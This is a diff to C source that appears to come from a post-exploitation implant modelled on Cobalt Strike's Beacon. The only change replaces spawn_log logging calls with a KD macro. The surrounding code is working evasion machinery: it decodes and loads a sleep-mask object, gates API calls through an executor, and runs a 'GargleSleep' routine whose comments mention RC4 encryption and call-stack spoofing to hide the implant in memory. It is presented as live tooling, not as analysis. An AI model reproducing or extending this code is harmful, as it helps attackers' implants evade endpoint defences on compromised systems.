@@ -78,14 +78,14 @@ static BOOL sm410_load(void)
 	memset(&obj, 0, sizeof(obj));
 	decoded = (char *)malloc(SLEEPMASK_REGION_PATCH);
 	if (decoded == NULL) {
-		spawn_log("sm410: no memory", 0);
+		KD("sm410: no memory", 0);
 		return FALSE;
 	}
 	dlen = sleepmask_decode(decoded, SLEEPMASK_REGION_PATCH, &contract);
 	if (dlen <= 16 || !contract) {
 		memset(decoded, 0, SLEEPMASK_REGION_PATCH);
 		free(decoded);
-		spawn_log("sm410: region has no 4.10 object len=", (long)dlen);
+		KD("sm410: region has no 4.10 object len=", (long)dlen);
 		return FALSE;
 	}
 
@@ -104,7 +104,7 @@ static BOOL sm410_load(void)
 	if (!command_inline_execute_object_parsed(decoded, prefix, entry, (char *)&obj, (int)sizeof(obj), 3) || obj.entry == NULL) {
 		memset(decoded, 0, SLEEPMASK_REGION_PATCH);
 		free(decoded);
-		spawn_log("sm410: load FAILED", 0);
+		KD("sm410: load FAILED", 0);
 		return FALSE;
 	}
 	/* the object lives in its own block now: nothing of it stays on the heap */
@@ -135,7 +135,7 @@ static BOOL sm410_gate(FUNCTION_CALL * fc)
 		gate_set_executor(NULL);
 		return FALSE;
 	}
-	spawn_log("sm410: call api=", (long)fc->function);
+	KD("sm410: call api=", (long)fc->function);
 	beacon_info_fill(&info, g_sm410_obj.base, g_sm410_obj.text, g_sm410_obj.total);
 	/* what the call's arguments point into stays in the clear (a settings
 	 * string handed to WinInet) - the built-in engine's rule */
@@ -147,7 +147,7 @@ static BOOL sm410_gate(FUNCTION_CALL * fc)
 #endif
 
 void GargleSleep(DWORD time) {
-	spawn_log("gargle: sleep time=", (long)time);
+	KD("gargle: sleep time=", (long)time);
 #if !defined(_M_IX86)
 	GARGLEF func;
 #endif
@@ -166,7 +166,7 @@ void GargleSleep(DWORD time) {
 	 * the built-in ones (interactive, worker threads, the switches). */
 	if (g_sm410_state == 0) {
 		g_sm410_state = sleepmask_contract() ? 1 : 2;
-		spawn_log("sm410: probe state=", (long)g_sm410_state);
+		KD("sm410: probe state=", (long)g_sm410_state);
 	}
 	if (g_sm410_state == 1) {
 		FUNCTION_CALL fc;
@@ -185,7 +185,7 @@ void GargleSleep(DWORD time) {
 			return;
 		/* the object failed to load: the executor is gone (sm410_gate), the
 		 * built-in engines take over */
-		spawn_log("sm410: fell back", 0);
+		KD("sm410: fell back", 0);
 	}
 
 	/* Phase 1: self-contained Gen3 window (RC4 + callstack spoof) first;
